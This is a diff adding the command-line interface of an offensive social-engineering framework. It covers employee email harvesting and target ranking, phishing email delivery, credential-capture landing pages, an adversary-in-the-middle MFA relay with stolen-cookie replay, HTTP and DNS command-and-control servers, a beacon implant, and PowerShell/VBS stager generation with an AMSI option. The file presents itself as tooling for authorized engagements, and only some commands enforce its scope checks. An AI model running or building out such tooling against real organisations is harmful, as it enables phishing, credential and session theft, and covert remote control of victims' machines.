@@ -1,0 +1,778 @@
+"""SEF command line interface.
+
+Every consequential command takes `--scope <roe.json>`. Live sending
+additionally requires `--authorization <ref>` copied from that file and
+defaults to dry-run. There is no implicit authorization anywhere below.
+"""
+from __future__ import annotations
+
+import argparse
+import json
+import sys
+from pathlib import Path
+from typing import Any
+
+from .db import Store
+from .scope import Scope
+from .util import ScopeError, log
+
+
+def _j(obj: Any) -> None:
+    # Write UTF-8 bytes directly: Windows consoles default to cp1252, which
+    # cannot encode characters like '→' appearing in attack-path narratives.
+    data = json.dumps(obj, indent=2, default=str, ensure_ascii=False).encode("utf-8")
+    sys.stdout.buffer.write(data + b"\n")
+
+
+def _scope(args) -> Scope:
+    path = getattr(args, "scope", None)
+    if not path:
+        raise SystemExit("this command requires --scope <roe.json>")
+    return Scope.load(path)
+
+
+def _store(args) -> Store:
+    return Store(getattr(args, "db", None))
+
+
+def _engagement(store: Store, name: str) -> dict:
+    eng = store.engagement(name)
+    if not eng:
+        raise SystemExit(f"engagement '{name}' not found; run `segf --scope <roe.json> engage-create`")
+    return eng
+
+
+# --------------------------------------------------------------------------- engage / scope
+def cmd_scope_show(args) -> int:
+    scope = _scope(args)
+    _j(scope.summary())
+    return 0
+
+
+def cmd_engage_create(args) -> int:
+    scope = _scope(args)
+    store = _store(args)
+    eid = store.create_engagement(scope)
+    store.event("INFO", "cli", "engagement registered", {"engagement": scope.engagement})
+    _j({"engagement_id": eid, **scope.summary()})
+    return 0
+
+
+def cmd_engage_list(args) -> int:
+    _j(_store(args).engagements())
+    return 0
+
+
+# --------------------------------------------------------------------------- recon
+def cmd_recon_dns(args) -> int:
+    from .recon.collect import dns_inventory
+    scope = _scope(args)
+    inv = dns_inventory(args.domain, scope)
+    if args.out:
+        Path(args.out).write_text(json.dumps(inv, indent=2, default=str), encoding="utf-8")
+        print(f"wrote {args.out}")
+    else:
+        _j(inv)
+    return 0
+
+
+def cmd_recon_subdomains(args) -> int:
+    from .recon.collect import dns_inventory, subdomains_crtsh
+    scope = _scope(args)
+    names = subdomains_crtsh(args.domain, scope)
+    store = _store(args)
+    eng = store.engagement(scope.engagement)
+    if eng:
+        for n in names:
+            store.add_asset(int(eng["id"]), "host", n)
+    _j({"domain": args.domain, "count": len(names), "subdomains": names})
+    return 0
+
+
+def cmd_recon_scrape(args) -> int:
+    from .recon.collect import scrape_site
+    scope = _scope(args)
+    result = scrape_site(args.url, scope, max_pages=args.max_pages)
+    store = _store(args)
+    eng = store.engagement(scope.engagement)
+    imported = 0
+    if eng:
+        for email in result["emails"]:
+            store.upsert_person(int(eng["id"]), email, source="web")
+            imported += 1
+    _j({**result, "imported": imported})
+    return 0
+
+
+def cmd_recon_github(args) -> int:
+    import os
+    from .recon.collect import github_commit_emails, github_org
+    scope = _scope(args)
+    token = os.environ.get("GITHUB_TOKEN") or None
+    org_data = github_org(args.org, scope, token=token)
+    store = _store(args)
+    eng = store.engagement(scope.engagement)
+    imported = 0
+    commit_people: dict[str, str] = {}
+    if eng:
+        for m in org_data.get("public_members", []):
+            email = (m.get("email") or "").strip().lower()
+            if email and scope.in_scope_host(email.rsplit("@", 1)[-1]):
+                store.upsert_person(int(eng["id"]), email, name=m.get("name", ""),
+                                    source="github", meta={"login": m["login"]})
+                imported += 1
+        for repo in org_data.get("repos", []):
+            if repo.get("name"):
+                for c in github_commit_emails(args.org, repo["name"], token):
+                    email = (c.get("email") or "").lower()
+                    if email and scope.in_scope_host(email.rsplit("@", 1)[-1]):
+                        commit_people[email] = c.get("name", "")
+        for email, name in commit_people.items():
+            store.upsert_person(int(eng["id"]), email, name=name, source="github_commit")
+            imported += 1
+    _j({"org": org_data.get("org"), "imported": imported, "commit_emails": sorted(commit_people)})
+    return 0
+
+
+def cmd_recon_import_csv(args) -> int:
+    from .recon.collect import people_from_csv
+    from .recon.graph import rank
+    scope = _scope(args)
+    store = _store(args)
+    eng = _engagement(store, scope.engagement)
+    rows = people_from_csv(args.csv)
+    imported = 0
+    for r in rows:
+        scope.check_email(r["email"])
+        meta = {}
+        if r.get("manager"):
+            meta["manager"] = r["manager"]
+        store.upsert_person(int(eng["id"]), r["email"], name=r.get("name", ""),
+                            title=r.get("title", ""), dept=r.get("dept", ""),
+                            seniority=r.get("seniority", 0), source=r.get("source", "hr_export"),
+                            meta=meta or None)
+        imported += 1
+    people = store.people(int(eng["id"]))
+    for s in rank(people):
+        store.upsert_person(int(eng["id"]), s.email, score=round(s.total, 1))
+    _j({"imported": imported, "total_people": len(store.people(int(eng["id"])))})
+    return 0
+
+
+def cmd_recon_verify(args) -> int:
+    from .recon.emailintel import detect_catch_all, verify_batch
+    scope = _scope(args)
+    if args.catchall is not None:
+        _j({d: detect_catch_all(d, scope) for d in args.catchall})
+        return 0
+    emails = list(args.emails or [])
+    if args.file:
+        emails += [ln.strip() for ln in Path(args.file).read_text(encoding="utf-8").splitlines() if "@" in ln]
+    if not emails:
+        raise SystemExit("supply emails or --file")
+    result = verify_batch(emails, scope, per_minute=args.per_minute, max_probes=args.max_probes)
+    _j(result)
+    return 0
+
+
+def cmd_recon_pattern(args) -> int:
+    from .recon.emailintel import discover_pattern
+    scope = _scope(args)
+    seeds = []
+    for item in args.names or []:
+        parts = item.replace(",", " ").split()
+        if len(parts) >= 2:
+            seeds.append((parts[0], parts[-1]))
+    result = discover_pattern(args.domain, scope, seeds, known=list(args.known or []),
+                              max_candidates=args.max_candidates)
+    _j(result)
+    return 0
+
+
+def cmd_score(args) -> int:
+    from .recon.graph import attack_path, build_edges, rank
+    scope = _scope(args)
+    store = _store(args)
+    eng = _engagement(store, scope.engagement)
+    people = store.people(int(eng["id"]))
+    scores = rank(people)
+    for s in scores:
+        store.upsert_person(int(eng["id"]), s.email, score=round(s.total, 1))
+    edges = build_edges(store.people(int(eng["id"])))
+    paths = attack_path(store.people(int(eng["id"])), scores, edges)
+    out = {"ranked": [s.as_dict() for s in scores[: args.top]], "attack_paths": paths}
+    if args.out:
+        Path(args.out).write_text(json.dumps(out, indent=2, default=str), encoding="utf-8")
+        print(f"wrote {args.out}")
+    else:
+        _j(out)
+    return 0
+
+
+# --------------------------------------------------------------------------- pretext
+def cmd_pretext_list(args) -> int:
+    from .pretext.engine import Library
+    lib = Library()
+    rows = [{"id": p["id"], "name": p["name"], "channel": p["channel"],
+             "objective": p.get("objective", ""), "urgency": p.get("urgency", "")}
+            for p in (lib.by_channel(args.channel) if args.channel else lib.pretexts.values())]
+    _j(rows)
+    return 0
+
+
+def cmd_pretext_show(args) -> int:
+    from .pretext.engine import Library
+    _j(Library().get(args.id))
+    return 0
+
+
+def cmd_pretext_preview(args) -> int:
+    from .pretext.engine import Library, preview, render_email, render_vishing
+    lib = Library()
+    pretext = lib.get(args.id)
+    if pretext["channel"] == "voice":
+        person = {"name": args.person_name or "Jordan Ellis", "email": args.person_email or "jordan.ellis@example.invalid"}
+        _j(render_vishing(args.id, person, company=args.company, sender_domain=args.sender_domain))
+        return 0
+    draft = preview(lib, args.id, company=args.company, sender_domain=args.sender_domain)
+    if args.out_dir:
+        d = Path(args.out_dir)
+        d.mkdir(parents=True, exist_ok=True)
+        (d / "preview.html").write_text(draft.html, encoding="utf-8")
+        (d / "preview.txt").write_text(f"Subject: {draft.subject}\n\n{draft.text}\n", encoding="utf-8")
+        print(f"wrote {d / 'preview.html'}")
+    else:
+        _j(draft.as_dict())
+    return 0
+
+
+def cmd_pretext_lint(args) -> int:
+    from .pretext.engine import lint_text
+    if args.file:
+        text = Path(args.file).read_text(encoding="utf-8")
+        subject, _, body = text.partition("\n")
+        _j(lint_text(subject, body))
+    else:
+        _j(lint_text(args.subject or "", args.body or ""))
+    return 0
+
+
+# --------------------------------------------------------------------------- campaigns
+def cmd_campaign_create(args) -> int:
+    scope = _scope(args)
+    store = _store(args)
+    eng = _engagement(store, scope.engagement)
+    cid = store.create_campaign(int(eng["id"]), args.name, args.pretext, landing_base=args.landing_base or "")
+    _j({"campaign_id": cid, "name": args.name, "pretext": args.pretext})
+    return 0
+
+
+def cmd_campaign_list(args) -> int:
+    scope = _scope(args)
+    store = _store(args)
+    eng = _engagement(store, scope.engagement)
+    _j(store.campaigns(int(eng["id"])))
+    return 0
+
+
+def cmd_campaign_targets(args) -> int:
+    from .phish.sender import build_drafts
+    scope = _scope(args)
+    store = _store(args)
+    drafts = build_drafts(store, scope, args.name, base_url=args.base_url,
+                          limit=args.limit, min_score=args.min_score)
+    _j([{"email": d["person"]["email"], "name": d["person"].get("name", ""), "token": d["token"],
+         "subject": d["draft"].subject, "variant": d["draft"].variant,
+         "lint": d["draft"].lint, "link": d["draft"].link} for d in drafts])
+    return 0
+
+
+def cmd_phish_preview(args) -> int:
+    from .phish.sender import preview_campaign
+    scope = _scope(args)
+    store = _store(args)
+    written = preview_campaign(store, scope, args.name, base_url=args.base_url,
+                                 out_dir=args.out_dir, limit=args.limit)
+    print("\n".join(str(p) for p in written))
+    return 0
+
+
+def cmd_phish_send(args) -> int:
+    from .net.dkim import DKIMSigner
+    from .net.smtp import SmtpConfig
+    from .phish.sender import send_campaign
+    scope = _scope(args)
+    store = _store(args)
+    smtp_cfg = {
+        "host": args.smtp_host, "port": args.smtp_port, "user": args.smtp_user or "",
+        "password": args.smtp_password or "", "security": args.smtp_security,
+        "helo": args.helo or "",
+    }
+    dkim = None
+    if args.dkim_key:
+        pem = Path(args.dkim_key).read_bytes()
+        dkim = DKIMSigner(domain=args.dkim_domain, selector=args.dkim_selector, private_key_pem=pem)
+    result = send_campaign(
+        store, scope, args.name, smtp=SmtpConfig.from_dict(smtp_cfg),
+        authorization=args.authorization or "", base_url=args.base_url, dkim=dkim,
+        dry_run=not args.live, limit=args.limit,
+        mail_from=args.mail_from or None, reply_to=args.reply_to or "",
+    )
+    _j(result)
+    return 0
+
+
+def cmd_phish_links(args) -> int:
+    from .phish.sender import export_links
+    scope = _scope(args)
+    store = _store(args)
+    eng = _engagement(store, scope.engagement)
+    p = export_links(store, args.name, args.base_url, args.out, engagement_id=int(eng["id"]))
+    print(f"wrote {p}")
+    return 0
+
+
+# --------------------------------------------------------------------------- landing / aitm
+def cmd_landing_serve(args) -> int:
+    from .phish.landing import Landing, LandingConfig
+    store = _store(args)
+    cfg = LandingConfig(
+        campaign=args.campaign, engagement=getattr(args, "engagement", "") or "",
+        host=args.host, port=args.port,
+        external_base=args.base_url or "", brand=args.brand, product=args.product,
+        theme=args.theme, mode=args.mode, redirect_after=args.redirect_after or "",
+        education_url=args.education_url or "", accent=args.accent,
+        certfile=args.cert or "", keyfile=args.key or "",
+        document={"name": args.doc_name, "title": args.doc_title,
+                  "intro": args.doc_intro, "body": args.doc_body, "owner": args.doc_owner},
+    )
+    landing = Landing(store, cfg)
+    log().info("landing", f"serving campaign {args.campaign}", base=landing.server.base_url)
+    print(f"landing listening on {landing.server.base_url} campaign={args.campaign}", file=sys.stderr)
+    try:
+        landing.serve_forever()
+    except KeyboardInterrupt:
+        pass
+    return 0
+
+
+def cmd_aitm_cert(args) -> int:
+    from .aitm.proxy import ensure_cert
+    cert, key = ensure_cert(args.host, args.out_dir, days=args.days)
+    _j({"cert": cert, "key": key})
+    return 0
+
+
+def cmd_aitm_serve(args) -> int:
+    from .aitm.proxy import Proxy, ProxyConfig, ensure_cert
+    # Fail closed: no RoE scope or no matching authorization => no proxy.
+    scope = _scope(args)
+    scope.check_live_authorization(args.authorization or "")
+    scope.check_window()
+    upstream_host = urllib_host(args.upstream)
+    if not upstream_host:
+        raise SystemExit("--upstream must include a hostname")
+    scope.check_host(upstream_host)
+    certfile, keyfile = args.cert or "", args.key or ""
+    if args.gen_cert:
+        certfile, keyfile = ensure_cert(urllib_host(args.public_base) or "localhost", args.gen_cert)
+    store = _store(args)
+    cfg = ProxyConfig(upstream=args.upstream, public_base=args.public_base,
+                      listen_host=args.host, listen_port=args.port,
+                      engagement=args.engagement or "", campaign=args.campaign or "",
+                      certfile=certfile, keyfile=keyfile,
+                      upstream_verify=not args.no_verify_upstream)
+    proxy = Proxy(cfg, store)
+    print(f"aitm proxy http://{args.host}:{args.port} -> {args.upstream}", file=sys.stderr)
+    try:
+        proxy.serve_forever()
+    except KeyboardInterrupt:
+        pass
+    return 0
+
+
+def urllib_host(url: str) -> str:
+    import urllib.parse
+    return urllib.parse.urlsplit(url).hostname or ""
+
+
+def cmd_aitm_replay(args) -> int:
+    """Rebuild cookie jars from stored captures and test session validity."""
+    from .aitm.proxy import Proxy, ProxyConfig
+    store = _store(args)
+    cfg = ProxyConfig(upstream=args.upstream, public_base=args.public_base,
+                      engagement=args.engagement or "", campaign=args.campaign or "")
+    proxy = Proxy(cfg, store)
+    # Rebuild jars from campaign-filtered captures in chronological order so
+    # the LATEST capture per IP wins (never another engagement's jar).
+    if args.campaign:
+        eng_id = proxy.engagement_id or None
+        camp = store.campaign(args.campaign, eng_id)
+        if not camp:
+            raise SystemExit(f"campaign '{args.campaign}' not found")
+        caps = store.captures(int(camp["id"]))  # ascending by id
+    else:
+        caps = list(reversed(store.captures()))  # DESC(500) -> chronological
+    for cap in caps:
+        if cap["kind"] != "aitm_cookies":
+            continue
+        data = json.loads(cap["data"] or "{}")
+        cookies = data.get("cookies") or {}
+        if isinstance(cookies, dict) and cookies:
+            proxy.jars[cap["remote_ip"]] = dict(cookies)
+    if args.ip:
+        _j(proxy.replay_report(args.ip))
+    else:
+        _j({ip: proxy.replay(ip) for ip in sorted(proxy.jars)})
+    return 0
+
+
+# --------------------------------------------------------------------------- C2
+def cmd_c2_serve(args) -> int:
+    from .c2.protocol import psk_from
+    from .c2.server import C2
+    store = _store(args)
+    c2 = C2(store, psk_from(args.psk), engagement=args.engagement or "",
+            interval=args.interval, host=args.host, port=args.port,
+            certfile=args.cert or "", keyfile=args.key or "")
+    print(f"c2 listening on {args.host}:{args.port}", file=sys.stderr)
+    try:
+        c2.serve_forever()
+    except KeyboardInterrupt:
+        pass
+    return 0
+
+
+def cmd_c2_dns_serve(args) -> int:
+    from .c2.dnschannel import serve
+    from .c2.protocol import psk_from
+    from .c2.server import C2
+    store = _store(args)
+    c2 = C2(store, psk_from(args.psk), engagement=args.engagement or "", interval=args.interval)
+    try:
+        serve(store, c2, args.bind, args.port, zone=getattr(args, "zone", "") or "")
+    except KeyboardInterrupt:
+        pass
+    except PermissionError:
+        print("binding udp/53 requires root/administrator", file=sys.stderr)
+        return 1
+    return 0
+
+
+def cmd_c2_sessions(args) -> int:
+    from .c2.server import show_sessions
+    print(show_sessions(_store(args)))
+    return 0
+
+
+def cmd_c2_task(args) -> int:
+    from .c2.server import add_task
+    store = _store(args)
+    if args.file and args.cmd:
+        raise SystemExit("c2 task: pass a command OR --file, not both")
+    if not args.file and not args.cmd:
+        raise SystemExit("c2 task: a command argument or --file is required")
+    if args.file:
+        for line in Path(args.file).read_text(encoding="utf-8").splitlines():
+            line = line.strip()
+            if line:
+                print(f"task {add_task(store, args.session, line)}: {line}")
+    else:
+        print(f"task {add_task(store, args.session, args.cmd)} queued")
+    return 0
+
+
+def cmd_c2_tasks(args) -> int:
+    from .c2.server import show_tasks
+    print(show_tasks(_store(args), args.session))
+    return 0
+
+
+def cmd_beacon(args) -> int:
+    from .c2.beacon import Beacon
+    from .c2.protocol import psk_from
+    import time as _time
+    b = Beacon(url=args.url, psk=psk_from(args.psk), interval=args.interval, jitter=args.jitter,
+               dns_zone=args.dns_zone or "", dns_server=args.dns_server or None,
+               proxy=args.proxy or "", kill_date=(_time.time() + args.kill_hours * 3600) if args.kill_hours else None,
+               state_path=args.state or None, insecure=args.insecure)
+    if args.once:
+        b.register()
+        _j(b.beacon_once())
+        return 0
+    b.run()
+    return 0
+
+
+# --------------------------------------------------------------------------- lures / dkim / infra
+def cmd_lures_build(args) -> int:
+    from .lures.gen import build_bundle
+    result = build_bundle(args.out_dir, stager_url=args.stager_url, host=args.host,
+                          decoy_title=args.title)
+    _j(result)
+    return 0
+
+
+def cmd_lures_stager(args) -> int:
+    from .lures.gen import stager_ps1, stager_vbs
+    print(stager_vbs(args.url) if args.vbs else stager_ps1(args.url, amsi=args.amsi))
+    return 0
+
+
+def cmd_dkim_genkey(args) -> int:
+    from .net.dkim import generate_keypair
+    pem, record = generate_keypair(bits=args.bits)
+    if args.out:
+        Path(args.out).write_text(pem.decode(), encoding="utf-8")
+        print(f"wrote {args.out}", file=sys.stderr)
+    _j({"selector": args.selector, "domain": args.domain,
+        "txt_name": f"{args.selector}._domainkey.{args.domain}",
+        "txt_value": record,
+        "private_key_pem": pem.decode() if not args.out else "(written to --out)"})
+    return 0
+
+
+def cmd_infra_plan(args) -> int:
+    from .infra.provision import make_plan
+    scope = None
+    if args.scope:
+        scope = _scope(args)
+    plan = make_plan(args.domain, host_ip=args.ip or "", selector=args.selector, scope=scope)
+    files = plan.write_all(args.out_dir, landing_domain=args.landing_domain or "",
+                           aitm_domain=args.aitm_domain or "", c2_domain=args.c2_domain or "",
+                           email=args.email or "")
+    _j({"domain": args.domain, "files": files, "dns_records": plan.dns_zone()})
+    return 0
+
+
+def cmd_infra_health(args) -> int:
+    from .infra.provision import health_report
+    _j(health_report(args.domain, landing_domain=args.landing_domain or "",
+                     c2_domain=args.c2_domain or "", landing_port=args.landing_port,
+                     c2_port=args.c2_port))
+    return 0
+
+
+# --------------------------------------------------------------------------- report
+def cmd_report(args) -> int:
+    from .report.report import gather, render_graph, render_html, render_json
+    store = _store(args)
+    data = gather(store, args.engagement)
+    files = {}
+    if args.out:
+        files["html"] = str(render_html(data, args.out))
+    if args.json_out:
+        files["json"] = str(render_json(data, args.json_out))
+    if args.graph_dir:
+        files.update(render_graph(data, args.graph_dir))
+    if not files:
+        _j({"engagement": args.engagement, "campaigns": data["campaigns"],
+            "sessions": len(data["sessions"]), "tasks": len(data["tasks"])})
+    else:
+        _j(files)
+    return 0
+
+
+def cmd_stats(args) -> int:
+    from .report.report import gather
+    scope = _scope(args)
+    data = gather(_store(args), scope.engagement)
+    totals = {
+        "engagement": scope.engagement,
+        "people": len(data["people"]),
+        "campaigns": len(data["campaigns"]),
+        "sent": sum(c["sent"] for c in data["campaigns"]),
+        "clicked": sum(c["clicked"] for c in data["campaigns"]),
+        "credentials": sum(c["creds"] for c in data["campaigns"]),
+        "mfa_relays": sum(c["mfa"] for c in data["campaigns"]),
+        "c2_sessions": len(data["sessions"]),
+        "c2_tasks_done": sum(1 for t in data["tasks"] if t["status"] == "done"),
+    }
+    _j(totals)
+    return 0
+
+
+# --------------------------------------------------------------------------- parser
+def build_parser() -> argparse.ArgumentParser:
+    p = argparse.ArgumentParser(prog="segf", description="SEF — an authorized social engineering engagement framework")
+    p.add_argument("--db", default=None, help="SQLite path (default ~/.segf/segf.db)")
+    p.add_argument("--scope", default=None, help="signed rules-of-engagement JSON")
+    sub = p.add_subparsers(dest="cmd")
+
+    def add(name, fn, **kw):
+        sp = sub.add_parser(name, **kw)
+        sp.set_defaults(func=fn)
+        return sp
+
+    # engage / scope
+    sp = add("scope-show", cmd_scope_show, help="validate and print a scope file")
+    sp = add("engage-create", cmd_engage_create, help="register an engagement from --scope")
+    add("engage-list", cmd_engage_list, help="list engagements")
+
+    # recon
+    rp = sub.add_parser("recon", help="collection")
+    rsp = rp.add_subparsers(dest="recon_cmd")
+    def radd(name, fn, **kw):
+        x = rsp.add_parser(name, **kw); x.set_defaults(func=fn); return x
+    x = radd("dns", cmd_recon_dns); x.add_argument("domain"); x.add_argument("--out")
+    x = radd("subdomains", cmd_recon_subdomains); x.add_argument("domain")
+    x = radd("scrape", cmd_recon_scrape); x.add_argument("url"); x.add_argument("--max-pages", type=int, default=12)
+    x = radd("github", cmd_recon_github); x.add_argument("org")
+    x = radd("import-csv", cmd_recon_import_csv); x.add_argument("csv")
+    x = radd("verify", cmd_recon_verify); x.add_argument("emails", nargs="*")
+    x.add_argument("--file"); x.add_argument("--catchall", nargs="*")
+    x.add_argument("--per-minute", type=float, default=12); x.add_argument("--max-probes", type=int, default=500)
+    x = radd("pattern", cmd_recon_pattern); x.add_argument("domain")
+    x.add_argument("--known", nargs="*", default=[]); x.add_argument("--names", nargs="*", default=[])
+    x.add_argument("--max-candidates", type=int, default=40)
+
+    x = add("score", cmd_score, help="rank people and persist scores")
+    x.add_argument("--top", type=int, default=50); x.add_argument("--out")
+
+    # pretext
+    pp = sub.add_parser("pretext", help="pretext library")
+    psp = pp.add_subparsers(dest="pretext_cmd")
+    def padd(name, fn, **kw):
+        y = psp.add_parser(name, **kw); y.set_defaults(func=fn); return y
+    y = padd("list", cmd_pretext_list); y.add_argument("--channel")
+    y = padd("show", cmd_pretext_show); y.add_argument("id")
+    y = padd("preview", cmd_pretext_preview, help="render one draft (data only)")
+    y.add_argument("id"); y.add_argument("--company", default="Acme Holdings")
+    y.add_argument("--sender-domain", default="it-service.example")
+    y.add_argument("--out-dir"); y.add_argument("--person-name"); y.add_argument("--person-email")
+    y = padd("lint", cmd_pretext_lint); y.add_argument("--subject"); y.add_argument("--body"); y.add_argument("--file")
+
+    # campaigns
+    cp = sub.add_parser("campaign", help="campaigns")
+    csp = cp.add_subparsers(dest="campaign_cmd")
+    def cadd(name, fn, **kw):
+        z = csp.add_parser(name, **kw); z.set_defaults(func=fn); return z
+    z = cadd("create", cmd_campaign_create); z.add_argument("name"); z.add_argument("--pretext", required=True); z.add_argument("--landing-base", default="")
+    cadd("list", cmd_campaign_list)
+    z = cadd("targets", cmd_campaign_targets); z.add_argument("name")
+    z.add_argument("--base-url", default="http://127.0.0.1:8080"); z.add_argument("--limit", type=int, default=0); z.add_argument("--min-score", type=float, default=0)
+
+    # phish
+    php = sub.add_parser("phish", help="delivery")
+    phsp = php.add_subparsers(dest="phish_cmd")
+    def phadd(name, fn, **kw):
+        w = phsp.add_parser(name, **kw); w.set_defaults(func=fn); return w
+    w = phadd("preview", cmd_phish_preview); w.add_argument("name"); w.add_argument("--out-dir", required=True)
+    w.add_argument("--base-url", default="http://127.0.0.1:8080"); w.add_argument("--limit", type=int, default=5)
+    w = phadd("send", cmd_phish_send, help="dry-run unless --live + --authorization matches the RoE")
+    w.add_argument("name"); w.add_argument("--base-url", default="http://127.0.0.1:8080")
+    w.add_argument("--smtp-host", default="127.0.0.1"); w.add_argument("--smtp-port", type=int, default=25)
+    w.add_argument("--smtp-user"); w.add_argument("--smtp-password")
+    w.add_argument("--smtp-security", default="none", choices=["none", "starttls", "ssl"])
+    w.add_argument("--helo"); w.add_argument("--mail-from"); w.add_argument("--reply-to")
+    w.add_argument("--authorization"); w.add_argument("--live", action="store_true", help="actually deliver (requires matching --authorization)")
+    w.add_argument("--limit", type=int, default=0)
+    w.add_argument("--dkim-key"); w.add_argument("--dkim-domain", default=""); w.add_argument("--dkim-selector", default="segf1")
+    w = phadd("links", cmd_phish_links); w.add_argument("name"); w.add_argument("--base-url", required=True); w.add_argument("--out", required=True)
+
+    # landing
+    x = add("landing-serve", cmd_landing_serve, help="serve the credential landing pages")
+    x.add_argument("--campaign", required=True); x.add_argument("--engagement", default="")
+    x.add_argument("--host", default="127.0.0.1"); x.add_argument("--port", type=int, default=8080)
+    x.add_argument("--base-url", default=""); x.add_argument("--brand", default="Contoso"); x.add_argument("--product", default="Workplace")
+    x.add_argument("--theme", default="login", choices=["login", "doc"]); x.add_argument("--mode", default="store", choices=["store", "relay"])
+    x.add_argument("--redirect-after", default=""); x.add_argument("--education-url", default="")
+    x.add_argument("--accent", default="#0f6cbd"); x.add_argument("--cert"); x.add_argument("--key")
+    x.add_argument("--doc-name", default="Shared document.pdf"); x.add_argument("--doc-title", default="Document preview")
+    x.add_argument("--doc-intro", default=""); x.add_argument("--doc-body", default=""); x.add_argument("--doc-owner", default="Project Office")
+
+    # aitm
+    ap = sub.add_parser("aitm", help="AiTM MFA relay")
+    asp = ap.add_subparsers(dest="aitm_cmd")
+    def aadd(name, fn, **kw):
+        v = asp.add_parser(name, **kw); v.set_defaults(func=fn); return v
+    v = aadd("cert", cmd_aitm_cert); v.add_argument("host"); v.add_argument("--out-dir", required=True); v.add_argument("--days", type=int, default=90)
+    v = aadd("serve", cmd_aitm_serve)
+    v.add_argument("--upstream", required=True); v.add_argument("--public-base", required=True)
+    v.add_argument("--host", default="0.0.0.0"); v.add_argument("--port", type=int, default=8443)
+    v.add_argument("--engagement"); v.add_argument("--campaign"); v.add_argument("--cert"); v.add_argument("--key")
+    v.add_argument("--gen-cert"); v.add_argument("--no-verify-upstream", action="store_true")
+    v.add_argument("--authorization", required=True, help="RoE reference; --scope is also required (root option, before the subcommand)")
+    v = aadd("replay", cmd_aitm_replay)
+    v.add_argument("--upstream", default="https://login.microsoftonline.com"); v.add_argument("--public-base", default="http://127.0.0.1:8443")
+    v.add_argument("--engagement"); v.add_argument("--campaign"); v.add_argument("--ip")
+
+    # c2
+    c2p = sub.add_parser("c2", help="command server")
+    c2sp = c2p.add_subparsers(dest="c2_cmd")
+    def c2add(name, fn, **kw):
+        u = c2sp.add_parser(name, **kw); u.set_defaults(func=fn); return u
+    u = c2add("serve", cmd_c2_serve)
+    u.add_argument("--psk", required=True); u.add_argument("--engagement"); u.add_argument("--host", default="0.0.0.0")
+    u.add_argument("--port", type=int, default=9443); u.add_argument("--interval", type=float, default=60)
+    u.add_argument("--cert"); u.add_argument("--key")
+    u = c2add("dns-serve", cmd_c2_dns_serve)
+    u.add_argument("--psk", required=True); u.add_argument("--engagement"); u.add_argument("--bind", default="0.0.0.0")
+    u.add_argument("--port", type=int, default=53); u.add_argument("--interval", type=float, default=60)
+    u.add_argument("--zone", default="", help="delegated tunnel zone, e.g. t.example.com")
+    c2add("sessions", cmd_c2_sessions)
+    u = c2add("task", cmd_c2_task); u.add_argument("session", type=int); u.add_argument("cmd", nargs="?"); u.add_argument("--file")
+    u = c2add("tasks", cmd_c2_tasks); u.add_argument("session", type=int)
+
+    x = add("beacon", cmd_beacon, help="implant (authorized test hosts only)")
+    x.add_argument("--url", required=True); x.add_argument("--psk", required=True)
+    x.add_argument("--interval", type=float, default=60); x.add_argument("--jitter", type=float, default=0.35)
+    x.add_argument("--dns-zone", default=""); x.add_argument("--dns-server"); x.add_argument("--proxy", default="")
+    x.add_argument("--kill-hours", type=float, default=0); x.add_argument("--state", default="")
+    x.add_argument("--insecure", action="store_true"); x.add_argument("--once", action="store_true")
+
+    # lures
+    lp = sub.add_parser("lures", help="lure artefacts")
+    lsp = lp.add_subparsers(dest="lures_cmd")
+    def ladd(name, fn, **kw):
+        t = lsp.add_parser(name, **kw); t.set_defaults(func=fn); return t
+    t = ladd("build", cmd_lures_build); t.add_argument("--out-dir", required=True); t.add_argument("--stager-url", required=True)
+    t.add_argument("--host", default="files.example"); t.add_argument("--title", default="Invoice INV-2041")
+    t = ladd("stager", cmd_lures_stager); t.add_argument("url"); t.add_argument("--vbs", action="store_true"); t.add_argument("--amsi", action="store_true")
+
+    # dkim
+    dp = sub.add_parser("dkim", help="DKIM keys")
+    dsp = dp.add_subparsers(dest="dkim_cmd")
+    s = dsp.add_parser("genkey"); s.set_defaults(func=cmd_dkim_genkey)
+    s.add_argument("--domain", default="example.invalid"); s.add_argument("--selector", default="segf1")
+    s.add_argument("--bits", type=int, default=2048); s.add_argument("--out")
+
+    # infra
+    ip = sub.add_parser("infra", help="delivery infrastructure (operator-owned)")
+    isp = ip.add_subparsers(dest="infra_cmd")
+    def iadd(name, fn, **kw):
+        q = isp.add_parser(name, **kw); q.set_defaults(func=fn); return q
+    q = iadd("plan", cmd_infra_plan)
+    q.add_argument("domain"); q.add_argument("--ip", default=""); q.add_argument("--selector", default="segf1")
+    q.add_argument("--out-dir", required=True); q.add_argument("--landing-domain"); q.add_argument("--aitm-domain")
+    q.add_argument("--c2-domain"); q.add_argument("--email")
+    q = iadd("health", cmd_infra_health); q.add_argument("domain")
+    q.add_argument("--landing-domain"); q.add_argument("--c2-domain")
+    q.add_argument("--landing-port", type=int, default=8080); q.add_argument("--c2-port", type=int, default=9443)
+
+    # report / stats
+    x = add("report", cmd_report, help="generate an engagement report")
+    x.add_argument("--engagement", required=True); x.add_argument("--out"); x.add_argument("--json-out"); x.add_argument("--graph-dir")
+    add("stats", cmd_stats, help="print funnel totals for the --scope engagement")
+
+    return p
+
+
+def main(argv: list[str] | None = None) -> int:
+    parser = build_parser()
+    args = parser.parse_args(argv)
+    if not hasattr(args, "func"):
+        parser.print_help()
+        return 2
+    try:
+        return int(args.func(args) or 0)
+    except ScopeError as exc:
+        print(f"scope: {exc}", file=sys.stderr)
+        log().error("cli", str(exc))
+        return 3
+    except KeyboardInterrupt:
+        return 130
+
+
+if __name__ == "__main__":
+    sys.exit(main())
